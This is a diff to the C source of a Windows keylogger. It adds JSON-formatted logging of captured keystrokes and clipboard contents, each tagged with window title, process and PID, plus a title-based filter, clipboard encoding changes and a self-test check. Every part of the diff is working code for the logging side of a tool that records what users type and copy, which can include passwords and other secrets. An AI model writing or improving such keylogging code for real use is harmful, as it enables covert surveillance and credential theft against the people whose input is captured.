@@ -14,6 +14,7 @@
 #include <strsafe.h>
 
 #include <stdio.h>
+#include <string.h>
 
 #define QUEUE_SLOTS   4
 #define BUFFER_CHARS  2048
@@ -108,12 +109,40 @@ static void rotate_if_needed(void) {
                       MOVEFILE_REPLACE_EXISTING | MOVEFILE_WRITE_THROUGH);
 }
 
+/* Writes one JSON object per record. Values are written piecewise so even a
+ * capped clipboard snapshot cannot overflow a fixed buffer. */
+static void write_json_record(const SYSTEMTIME *when, const wchar_t *type,
+                              const wchar_t *title, const wchar_t *process,
+                              DWORD pid, const wchar_t *text) {
+    wchar_t stamp[64], head[TINKY_PATH];
+
+    json_timestamp(stamp, ARRAYSIZE(stamp), when);
+    (void)StringCchPrintfW(head, ARRAYSIZE(head),
+                           L"{\"ts\":\"%s\",\"type\":\"%s\",\"title\":", stamp, type);
+    (void)append_text(g_cfg.path, head);
+    (void)append_json_string(g_cfg.path, title);
+    (void)append_text(g_cfg.path, L",\"process\":");
+    (void)append_json_string(g_cfg.path, process);
+    (void)StringCchPrintfW(head, ARRAYSIZE(head), L",\"pid\":%lu,\"text\":",
+                           (unsigned long)pid);
+    (void)append_text(g_cfg.path, head);
+    (void)append_json_string(g_cfg.path, text);
+    (void)append_text(g_cfg.path, L"}\r\n");
+}
+
 /* Writes one block: header, keystrokes, newline.
  * This is the only place the keylogger touches the disk.
  */
 static void write_block(const block *item) {
     wchar_t header[TINKY_PATH];
     wchar_t date[64], time[64];
+
+    rotate_if_needed();
+    if (g_cfg.json_output) {
+        write_json_record(&item->when, L"keys", item->title, item->process,
+                          item->pid, item->text);
+        return;
+    }
 
     (void)GetDateFormatEx(LOCALE_NAME_USER_DEFAULT, 0, &item->when, NULL, date, 64, NULL);
     (void)GetTimeFormatEx(LOCALE_NAME_USER_DEFAULT, 0, &item->when, NULL, time, 64);
@@ -127,7 +156,6 @@ static void write_block(const block *item) {
                                date, time, item->title, (unsigned long)item->pid);
     }
 
-    rotate_if_needed();
     (void)append_text(g_cfg.path, header);
     (void)append_text(g_cfg.path, item->text);
     (void)append_text(g_cfg.path, L"\r\n");
@@ -137,16 +165,21 @@ static void write_block(const block *item) {
  * header as keyboard blocks. The format is intentionally synchronous: closing
  * and flushing the file makes the text available to readers immediately.
  */
-static void write_clipboard(const char *text, DWORD text_bytes) {
+static void write_clipboard(const wchar_t *text, int chars) {
     wchar_t header[TINKY_PATH];
     wchar_t date[64], time[64];
     SYSTEMTIME when;
     HWND foreground;
-    HANDLE file;
-    DWORD written;
+    int        bytes;
+    char      *utf8;
+    HANDLE     file;
+    DWORD      written;
     static const char prefix[] = "[CLIPBOARD]: ";
     static const char newline[] = "\r\n";
 
+    if (text == NULL || chars <= 0) {
+        return;
+    }
     foreground = GetForegroundWindow();
     flush_current();               /* pending keys belong to the old window */
     refresh_context(foreground);
@@ -154,6 +187,21 @@ static void write_clipboard(const char *text, DWORD text_bytes) {
         return;
     }
     GetLocalTime(&when);
+    rotate_if_needed();
+
+    if (g_cfg.json_output) {
+        wchar_t *copy = (wchar_t *)HeapAlloc(GetProcessHeap(), 0,
+                                             ((SIZE_T)chars + 1) * sizeof(wchar_t));
+        if (copy != NULL) {
+            memcpy(copy, text, (SIZE_T)chars * sizeof(wchar_t));
+            copy[chars] = L'\0';
+            write_json_record(&when, L"clipboard", g_ctx.title, g_ctx.process,
+                              g_ctx.pid, copy);
+            (void)HeapFree(GetProcessHeap(), 0, copy);
+        }
+        return;
+    }
+
     (void)GetDateFormatEx(LOCALE_NAME_USER_DEFAULT, 0, &when, NULL, date, 64, NULL);
     (void)GetTimeFormatEx(LOCALE_NAME_USER_DEFAULT, 0, &when, NULL, time, 64);
 
@@ -165,18 +213,28 @@ static void write_clipboard(const char *text, DWORD text_bytes) {
         (void)StringCchPrintfW(header, TINKY_PATH, L"[%s %s] - '%s' (pid %lu)\r\n",
                                date, time, g_ctx.title, (unsigned long)g_ctx.pid);
     }
-    rotate_if_needed();
     (void)append_text(g_cfg.path, header);
+
+    bytes = WideCharToMultiByte(CP_UTF8, 0, text, chars, NULL, 0, NULL, NULL);
+    if (bytes <= 0) {
+        return;
+    }
+    utf8 = (char *)HeapAlloc(GetProcessHeap(), 0, (SIZE_T)bytes);
+    if (utf8 == NULL) {
+        return;
+    }
+    (void)WideCharToMultiByte(CP_UTF8, 0, text, chars, utf8, bytes, NULL, NULL);
     file = CreateFileW(g_cfg.path, FILE_APPEND_DATA,
                        FILE_SHARE_READ | FILE_SHARE_WRITE,
                        NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
     if (file != INVALID_HANDLE_VALUE) {
         (void)WriteFile(file, prefix, (DWORD)(sizeof(prefix) - 1), &written, NULL);
-        (void)WriteFile(file, text, text_bytes, &written, NULL);
+        (void)WriteFile(file, utf8, (DWORD)bytes, &written, NULL);
         (void)WriteFile(file, newline, (DWORD)(sizeof(newline) - 1), &written, NULL);
         (void)FlushFileBuffers(file);
         (void)CloseHandle(file);
     }
+    (void)HeapFree(GetProcessHeap(), 0, utf8);
 }
 
 /* Queues the in-memory block together with its context. Memory only,
@@ -327,7 +385,8 @@ static void refresh_context(HWND foreground) {
     (void)StringCchCopyW(g_ctx.process, TINKY_NAME, process);
     (void)StringCchCopyW(g_ctx.user, TINKY_NAME, account);
     g_ctx.muted = (process[0] != L'\0' && list_has(g_cfg.ignore_processes, process)) ||
-                  (account[0] != L'\0' && list_has(g_cfg.ignore_users, account));
+                  (account[0] != L'\0' && list_has(g_cfg.ignore_users, account)) ||
+                  !title_allowed(&g_cfg, g_ctx.title);
 }
 
 /* TRUE when the foreground window belongs to an ignored process or user.
@@ -562,9 +621,6 @@ static void handle_clipboard(HWND window) {
             const wchar_t *wide = (const wchar_t *)locked;
             SIZE_T available = GlobalSize(handle) / sizeof(wchar_t);
             SIZE_T i;
-            int chars = 0;
-            int need;
-            char *utf8;
 
             /* Stop scanning at the cap, even if the string is unterminated. */
             if (available > CLIPBOARD_MAX_CHARS + 1) {
@@ -575,19 +631,7 @@ static void handle_clipboard(HWND window) {
             if (i > CLIPBOARD_MAX_CHARS) {
                 i = CLIPBOARD_MAX_CHARS;
             }
-            chars = (int)i;
-            need = WideCharToMultiByte(CP_UTF8, 0, wide, chars, NULL, 0, NULL, NULL);
-            if (need > 0) {
-                utf8 = (char *)HeapAlloc(GetProcessHeap(), 0, (SIZE_T)need);
-                if (utf8 != NULL) {
-                    int converted = WideCharToMultiByte(CP_UTF8, 0, wide, chars,
-                                                        utf8, need, NULL, NULL);
-                    if (converted > 0) {
-                        write_clipboard(utf8, (DWORD)converted);
-                    }
-                    (void)HeapFree(GetProcessHeap(), 0, utf8);
-                }
-            }
+            write_clipboard(wide, (int)i);
         }
         (void)GlobalUnlock(handle);
     }
@@ -734,6 +778,10 @@ static int self_test(void) {
     write_queue();
 
     ok = contains(g_cfg.path, L"hello[ENTER][BACKSPACE][TAB]");
+    if (ok && g_cfg.json_output) {
+        ok = contains(g_cfg.path, L"\"type\":\"keys\"") &&
+             contains(g_cfg.path, L"\"text\":\"hello[ENTER][BACKSPACE][TAB]\"");
+    }
     if (ok) {
         console_out(L"self test: PASS (context, conversion, buffering and log format)\n");
         (void)DeleteFileW(g_cfg.path);
